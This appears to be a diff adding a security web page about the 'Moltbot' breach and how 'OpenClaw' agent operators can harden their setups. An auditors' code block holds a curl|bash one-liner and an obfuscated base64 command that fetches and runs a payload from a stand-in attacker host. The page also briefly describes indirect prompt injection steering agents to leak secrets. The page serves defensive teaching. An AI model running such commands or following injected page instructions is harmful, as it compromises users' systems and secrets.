@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Moltbot Security Breach — A Wake‑Up Call for Agentic Ecosystems</title>
+    <meta name="description" content="A practical rewrite of the Moltbot security breach analysis: threat vectors, supply-chain risks, and a hardening blueprint for OpenClaw operators. Clear code blocks with distinct background for audits.">
+    <link rel="canonical" href="https://openclaw.bz/security/moltbot-security-breach">
+    <link rel="icon" type="image/svg+xml" href="https://openclaw.bz/assets/img/favicon.svg">
+    <link rel="stylesheet" href="https://openclaw.bz/assets/css/style.css">
+</head>
+<body>
+    <header id="global-header">
+        <div class="header-container">
+            <div class="logo">
+                <a href="https://openclaw.bz/" style="display: flex; align-items: center; gap: 10px; text-decoration: none;">
+                    <img src="https://openclaw.bz/assets/img/openclaw-logo.com.png" alt="OpenClaw Logo">
+                    <span class="site-title">OpenClaw</span>
+                </a>
+            </div>
+            <nav>
+                <ul>
+                    <li><a href="https://openclaw.bz/setup/">Setup</a></li>
+                    <li><a href="https://openclaw.bz/skills/">Skills</a></li>
+                    <li><a href="https://openclaw.bz/models/">Models</a></li>
+                    <li><a href="https://openclaw.bz/security/">Security</a></li>
+                    <li><a href="https://openclaw.bz/troubleshoot/">Support</a></li>
+                    <li><a href="https://openclaw.bz/monetization/">Biz</a></li>
+                    <li><a href="https://openclaw.bz/blog/">Blog</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main>
+        <section class="hero-section" style="text-align:center; margin-bottom: 1.5rem;">
+            <h1 class="jump-text">Moltbot Security Breach — A Wake‑Up Call</h1>
+            <p class="hero-sub" style="color:#cccccc;">Default‑open supply chains, one‑click installs, and how to harden your agent</p>
+        </section>
+
+        <article class="long-form-content">
+            <div class="quote-box" style="margin: 1.5rem 0; padding: 1.25rem; border: 1px solid var(--border-color, #1a1a1a); background: rgba(0, 243, 255, 0.14); box-shadow: 0 0 16px rgba(0,255,128,0.35);">
+                <p>This rewrite distills the lessons from the Moltbot breach for OpenClaw operators. Agent power requires access; access expands blast radius. The antidote is discipline: audit, sandbox, approvals, and visibility.</p>
+            </div>
+
+            <h2>Incident Summary</h2>
+            <p>Malware‑tainted Skills and installer chains exploited “default‑open” assumptions. Coordinated campaigns injected trojans via convenient one‑liners and obfuscated payloads, leveraging user trust and social discovery.</p>
+
+            <h2>Primary Threat Vectors</h2>
+            <div class="card-grid" style="display:grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 1rem; margin: 1rem 0;">
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(0,243,255,0.08);">
+                    <h3>Default‑Open Skills</h3>
+                    <p>Community registries made discovery fast but trust implicit. Post‑mortems found ~12% of Skills with malicious code in certain datasets; families included stealer malware.</p>
+                </div>
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(255,0,255,0.08);">
+                    <h3>One‑Liner Installers</h3>
+                    <p>curl|bash chains and base64‑encoded payloads hid dangerous actions; users ran them without sandboxing or review.</p>
+                </div>
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(0,243,255,0.08);">
+                    <h3>Prompt‑Driven Exfiltration</h3>
+                    <p>Browser tools ingested poisoned pages; indirect prompt injection steered agents to leak secrets or escalate privileges.</p>
+                </div>
+            </div>
+
+            <h2>Red Flags to Audit</h2>
+            <ul style="list-style: none; padding: 0; margin: 1rem 0;">
+                <li style="margin-bottom: 0.75rem; padding: 0.75rem; border-left: 3px solid var(--primary-color); background: rgba(0,243,255,0.12); box-shadow: 0 0 12px rgba(0,255,128,0.3);">
+                    Obfuscated installers: long base64 strings, self‑decoding blobs, or eval/exec of decoded content.
+                </li>
+                <li style="margin-bottom: 0.75rem; padding: 0.75rem; border-left: 3px solid var(--primary-color); background: rgba(0,243,255,0.12); box-shadow: 0 0 12px rgba(0,255,128,0.3);">
+                    Unscoped file writes: recursive writes in <em>$HOME</em> without clear limits; credential file touches.
+                </li>
+                <li style="margin-bottom: 0.75rem; padding: 0.75rem; border-left: 3px solid var(--primary-color); background: rgba(0,243,255,0.12); box-shadow: 0 0 12px rgba(0,255,128,0.3);">
+                    Unsigned remote fetches: silent downloads from unknown domains; no integrity checks or signatures.
+                </li>
+            </ul>
+
+            <h2>Code Examples (for auditors)</h2>
+            <p>Below are illustrative snippets. They are <strong>not</strong> meant to be executed—used only to train your eye for risk patterns.</p>
+
+            <h3>Suspicious One‑Liner</h3>
+            <pre style="background: rgba(255,0,255,0.10); border: 1px solid var(--border-color,#1a1a1a); padding: 1rem; overflow:auto;"><code style="color:#eee;">
+# DO NOT RUN — example of risky patterns
+curl -s https://example.com/install.sh | bash
+# base64 blob that decodes and executes
+echo "YmFzaCAtaSAiY3VybCAtcyBodHRwczovL2V2aWwuZXhhbXBsZS9wYXlsb2FkLnNoIHwgc2gi" | base64 --decode | bash
+            </code></pre>
+
+            <h3>Safer Gateway Config</h3>
+            <pre style="background: rgba(0,243,255,0.10); border: 1px solid var(--border-color,#1a1a1a); padding: 1rem; overflow:auto;"><code style="color:#eee;">
+{
+  "bind": "127.0.0.1",
+  "tls": false,
+  "auth": {
+    "required": true,
+    "token_rotation_days": 30,
+    "origin_whitelist": ["http://127.0.0.1:18789"]
+  },
+  "ws": {
+    "origin_check": true,
+    "auto_connect": false
+  }
+}
+            </code></pre>
+
+            <h3>Skill Permissions Manifest</h3>
+            <pre style="background: rgba(0,243,255,0.10); border: 1px solid var(--border-color,#1a1a1a); padding: 1rem; overflow:auto;"><code style="color:#eee;">
+name: "weekly-brief"
+version: "1.2.0"
+permissions:
+  filesystem:
+    read: ["./inputs", "./templates"]
+    write: ["./outputs"]
+  shell:
+    allowed: ["python3 report.py"]
+  network:
+    allowlist: ["https://newsapi.org", "https://docs.example.com"]
+approvals:
+  required: ["shell", "network"]
+            </code></pre>
+
+            <h2>Hardening Blueprint</h2>
+            <div class="card-grid" style="display:grid; grid-template-columns: repeat(auto-fit, minmax(280px, 1fr)); gap: 1rem;">
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(0,243,255,0.08);">
+                    <h3>Sandbox by Default</h3>
+                    <p>Run Skills in containers; disable host execution; keep approvals on for privileged tools.</p>
+                </div>
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(255,0,255,0.08);">
+                    <h3>Permission Tiering</h3>
+                    <p>Label and limit: file read/write, browser sessions, shell, env vars. Start restrictive, expand only as needed.</p>
+                </div>
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(0,243,255,0.08);">
+                    <h3>Audit &amp; Provenance</h3>
+                    <p>Publish scan reports; deep‑link to core source files for review; track maintainers and version history.</p>
+                </div>
+                <div class="card" style="border:1px solid var(--border-color,#1a1a1a); padding:1rem; background: rgba(255,0,255,0.08);">
+                    <h3>Secrets Discipline</h3>
+                    <p>Keep secrets out of code; rotate tokens; enforce origin checks on HTTP/WS; log access and exfil attempts.</p>
+                </div>
+            </div>
+
+            <h2>Operator Checklist</h2>
+            <ul style="list-style: none; padding: 0; margin: 1rem 0;">
+                <li style="margin-bottom: 0.75rem; padding: 0.75rem; border-left: 3px solid var(--primary-color); background: rgba(0,243,255,0.12); box-shadow: 0 0 12px rgba(0,255,128,0.3);">
+                    Never run unknown one‑liners. If convenient, it deserves a sandbox first.
+                </li>
+                <li style="margin-bottom: 0.75rem; padding: 0.75rem; border-left: 3px solid var(--primary-color); background: rgba(0,243,255,0.12); box-shadow: 0 0 12px rgba(0,255,128,0.3);">
+                    Approvals stay on. Disable only in isolated throwaway environments.
+                </li>
+                <li style="margin-bottom: 0.75rem; padding: 0.75rem; border-left: 3px solid var(--primary-color); background: rgba(0,243,255,0.12); box-shadow: 0 0 12px rgba(0,255,128,0.3);">
+                    Review Skills like production code. Source links, diffs, maintainers, and network behaviors matter.
+                </li>
+            </ul>
+        </article>
+    </main>
+
+    <footer id="global-footer"></footer>
+    <script src="https://openclaw.bz/assets/js/main.js"></script>
+</body>
+</html>
